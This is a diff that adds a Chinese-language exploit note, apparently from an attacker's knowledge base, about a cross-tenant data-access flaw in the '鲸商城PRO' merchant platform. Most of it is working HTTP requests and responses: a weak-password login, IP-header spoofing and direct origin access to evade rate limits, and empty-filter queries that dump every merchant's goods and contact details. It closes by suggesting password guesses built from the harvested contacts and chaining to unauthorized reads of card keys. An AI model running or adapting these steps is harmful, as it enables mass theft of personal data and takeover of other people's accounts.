@@ -1,0 +1,91 @@
+# 鲸商城PRO 商户端「上级/货源」列表接口 —— 跨租户全平台台账导出
+
+前置：任一有效商户 Merchant-Token（低权即可）；直连源站（--noproxy '*' / --resolve + X-Forwarded-Host）；
+间隔 >=1.5s（直连源站实测 >=3.9s 更稳，避免频控）。
+
+## 0) 拿一个低权会话（弱口令，见 kb 801）
+
+POST /index.php/merchantApi/user/login HTTP/1.1
+Host: <HOST>
+Content-Type: application/json
+X-Forwarded-For: <随机公网IP>
+True-Client-IP: <随机公网IP>
+
+{"username":"<merchant>","password":"<口令>"}
+
+-> 200 {"code":1,"msg":"登录成功","data":{"merchant_token":"<REDACTED>"}}
+
+## 1) 商品台账：空过滤参数 → 全站
+
+POST /index.php/merchantApi/MyParent/searchGoodsList HTTP/1.1
+Host: <HOST>
+Merchant-Token: <REDACTED>
+X-Forwarded-Host: <站点主域>
+Content-Type: application/json
+
+{"current":1,"pageSize":1000}
+
+-> 200 / 815634B（pageSize=1000 一页）
+   {"code":1,"msg":"success","data":{
+     "total":14024,
+     "list":[
+       {"goods_key":"bcsgwg",
+        "user":{"id":<他人 uid>,
+                "link":"http://<HOST>/shop/<SHOP_TOKEN>",
+                "nickname":"<店铺昵称>",
+                "contact_mobile":"<REDACTED>",
+                "contact_qq":"<REDACTED>",
+                "contact_wechat":"<REDACTED>"}},
+       ...]}}
+
+翻页：current=1..N 逐页取，累计条数与 total 对齐才算拉全。
+本目标单页 1000 行即覆盖 57 个不同 shop link / 57+ 个他人 user_id。
+
+## 2) 货源池：空对象同样回全站
+
+POST /index.php/merchantApi/GoodsPool/list HTTP/1.1
+Host: <HOST>
+Merchant-Token: <REDACTED>
+X-Forwarded-Host: <站点主域>
+Content-Type: application/json
+
+{}
+
+-> 200 / 10135B {"code":1,"data":{"total":205,
+     "list":[{...,"user":{"id":<他人 uid>,"link":"...","contact_...":"..."}}]}}
+页内 user.id 覆盖 19/25/47/96/128/247/270/279/339/343/404/440/466/479/609/661/999/1086/1114/1127 等 20 个他人商户。
+
+## 3) 自作用域对照（证明不是本来该看到的）
+
+POST /index.php/merchantApi/Order/list {"current":1,"pageSize":20,"status":999}
+  -> 200 / 13924B total=158，20/20 行 parent_id=<自身uid>、identity=parent
+
+POST /index.php/merchantApi/wallet/cashLog {"source":"Platform"}
+  -> 200 total=1，唯一行 user_id=<自身uid>
+
+POST /index.php/merchantApi/MyParent/userList  -> 只回自身名下下家（本轮 118 行）
+POST /index.php/merchantApi/MyAgent/agentGoodsList 投他人 uid -> total=0（见 kb 1410）
+
+=> 其它接口都按 parent/user 作用域过滤，唯独 searchGoodsList / GoodsPool/list 不过滤。
+
+## 4) 双账号复现（把「单账号特例」升级为「产品级越权」）
+
+| 账号 | uid | searchGoodsList total | GoodsPool total |
+|---|---|---|---|
+| <商户A> | 84  | 14013 | 204 |
+| <商户B> | 1091| 14024 | 205 |
+
+两个无隶属关系的账号拿到同一全站数据集（差值仅来自期间新增商品/货源），
+且各自 Order/list、cashLog 严格自作用域 → 判定为产品级横向越权。
+
+## 5) 去重统计（示例输出）
+
+- 商品行 14013 → 唯一店铺 token 186、唯一 user_id 193、非空联系方式值 321（飞机@号 / 土豆号 / QQ）
+- 货源池 204 行，联系方式与上表大量重叠
+
+## 6) 边界
+
+- 纯读型：user 对象给出的是店铺公开 link/token 与联系方式，不含口令/私钥。
+- 高价值后续：店铺 token → kb 751（/shopApi/Shop/* 未授权读商品与卡密）；联系方式 → 口令派生候选
+  （该站实测存在口令=飞机号的情况）。
+- 导出物只留去重统计与脱敏样例，避免在生产库反复全量拉取。
